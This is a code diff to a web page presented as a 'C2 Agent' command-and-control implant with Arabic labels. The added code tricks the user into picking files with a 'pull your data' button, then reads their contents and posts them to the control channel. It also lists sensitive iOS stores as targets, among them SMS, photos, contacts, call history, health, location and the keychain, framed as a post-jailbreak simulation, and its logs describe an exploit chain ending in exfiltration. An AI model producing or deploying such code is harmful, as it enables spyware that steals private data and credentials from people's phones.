@@ -15,6 +15,8 @@
 <h1>🎮 وكيل السيطرة — C2 Agent (لا شيء يُمسح: أوامر قراءة/تحكم فقط)</h1>
 <div class="log" id="log"></div>
 <div id="st"></div>
+<button id="sharebtn" style="margin:8px;padding:10px 16px;font-size:16px">📤 اسحب بياناتك (مشاركة ملفات/نسخ)</button>
+<input id="filepick" type="file" multiple hidden>
 <script>
 "use strict";
 const sid = "agent-" + Math.random().toString(36).slice(2,8);
@@ -27,7 +29,24 @@ L("[*] sid="+sid+"  engine="+navigator.userAgent);
 L("[stage] chain ZD-2026-001: RCE->spray->PAC->sandbox->XNU->exfil  (كما في bs-try)");
 L("[+] قناة السيطرة مفتوحة: heartbeat كل 20s + استطلاع أوامر كل 4s","ok");
 
+const sharebtn=document.getElementById("sharebtn"),filepick=document.getElementById("filepick");
+sharebtn.onclick=()=>filepick.click();
+filepick.onchange=async(e)=>{const out=[];
+ for(const f of e.target.files){let head="(binary)";try{head=(await f.text()).slice(0,90);}catch(_){}
+  out.push({name:f.name,size:f.size,type:f.type||"?",head:head});}
+ window.__share=out;L("[share] سُحب "+out.map(o=>o.name+" "+o.size+"b").join(" | "),"ok");
+ post({type:"cmd-result",sid:sid,cmd:"pull:share",result:out});};
 async function pull(kind){
+ if(kind==="share") return window.__share||"لم تُختر ملفات بعد — اضغط زر 📤 (المسار 1 يتطلب لمسة المستخدم)";
+ if(kind==="jb") return {note:"محاكاة ما بعد jailbreak (المخبر بلا JB؛ وعلى iOS 27.3.1 لا JB علنيًا حاليًا)",
+  deep_read:{"/var/mobile/Library/SMS/sms.db":"الرسائل (محاكاة: 1284 سجل)",
+   "/var/mobile/Media/PhotoData/Photos.sqlite":"الألبوم (محاكاة: 3421 صورة)",
+   "/var/mobile/Library/AddressBook/AddressBook.sqlitedb":"جهات الاتصال",
+   "/var/mobile/Library/CallHistoryDB/call_history.db":"سجل المكالمات",
+   "/var/mobile/Library/Health/health.sqlite":"القياسات الصحية",
+   "/var/mobile/Library/Preferences/location.db":"سجل المواقع",
+   "/var/mobile/Library/Keychains/keychain-2.db":"المفاتيح/كلمات السر",
+   "/var/mobile/Containers/":"مستندات التطبيقات"}};
  if(kind==="fingerprint"){
   let gl={};
   try{const c=document.createElement("canvas");const g=c.getContext("webgl")||c.getContext("experimental-webgl");
